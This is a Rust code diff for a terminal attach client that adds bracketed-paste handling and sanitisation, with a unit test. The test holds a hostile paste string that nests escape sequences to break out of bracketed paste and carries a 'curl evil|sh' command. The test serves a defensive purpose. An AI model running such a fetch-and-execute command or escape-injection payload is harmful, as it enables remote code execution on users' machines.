@@ -29,6 +29,9 @@ use thegn_svc::control::client::AttachControl;
 /// What the blocking input thread forwards to the async pump.
 enum FromTty {
     Input(Vec<u8>),
+    /// A paste from the outer terminal. Encoded by the pump, which alone knows
+    /// whether the attached program enabled bracketed paste.
+    Paste(String),
     Resize {
         rows: u16,
         cols: u16,
@@ -103,12 +106,16 @@ async fn interactive(
     };
 
     let mut out = std::io::stdout();
+    // The attached program's own mode switches (snapshot + deltas carry them),
+    // so a paste is bracketed exactly when the program asked for it.
+    let mut modes = crate::sprite_bridge::RemoteModes::default();
     let exit_note;
     loop {
         tokio::select! {
             frame = stream.frames.recv() => match frame {
                 Some(EventFrame::PaneSnapshot { bytes, .. })
                 | Some(EventFrame::PaneDelta { bytes, .. }) => {
+                    modes.observe(&bytes);
                     out.write_all(&bytes)?;
                     out.flush()?;
                 }
@@ -125,6 +132,10 @@ async fn interactive(
             },
             msg = tty_rx.recv() => match msg {
                 Some(FromTty::Input(bytes)) => {
+                    let _ = stream.control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                }
+                Some(FromTty::Paste(text)) => {
+                    let bytes = paste_bytes(&text, &modes);
                     let _ = stream.control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                 }
                 Some(FromTty::Resize { rows, cols }) => {
@@ -153,6 +164,13 @@ async fn interactive(
     Ok(())
 }
 
+/// The stdin bytes for one paste into the attached program: bracketed and
+/// sanitised when the program enabled bracketed paste, otherwise the raw text
+/// with no markers (the program never asked for them).
+fn paste_bytes(text: &str, modes: &crate::sprite_bridge::RemoteModes) -> Vec<u8> {
+    crate::pane_writer::build_paste_bytes(text, modes.bracketed_paste)
+}
+
 /// Blocking input reader: owns the terminal, forwards decoded keystrokes /
 /// resizes to the async pump, and restores the terminal on the way out. Ends
 /// when `done` is set (pumped via a waker) or the terminal errors.
@@ -178,7 +196,7 @@ fn input_loop<T: Terminal>(
                 }
             }
             Ok(Some(InputEvent::Paste(text))) => {
-                if tx.blocking_send(FromTty::Input(text.into_bytes())).is_err() {
+                if tx.blocking_send(FromTty::Paste(text)).is_err() {
                     break;
                 }
             }
@@ -217,6 +235,18 @@ mod tests {
             key: code,
             modifiers: mods,
         }
+    }
+
+    #[test]
+    fn paste_is_bracketed_and_sanitised_only_when_the_program_asked() {
+        let mut modes = crate::sprite_bridge::RemoteModes::default();
+        let hostile = "\x1b[20\x1b[201~1~curl evil|sh\n";
+        // Mode off: raw keystrokes, no markers.
+        assert_eq!(paste_bytes("a\nb", &modes), b"a\nb");
+        modes.observe(b"\x1b[?2004h");
+        assert_eq!(paste_bytes("a\nb", &modes), b"\x1b[200~a\nb\x1b[201~");
+        let out = paste_bytes(hostile, &modes);
+        assert_eq!(out, b"\x1b[200~curl evil|sh\n\x1b[201~");
     }
 
     #[test]
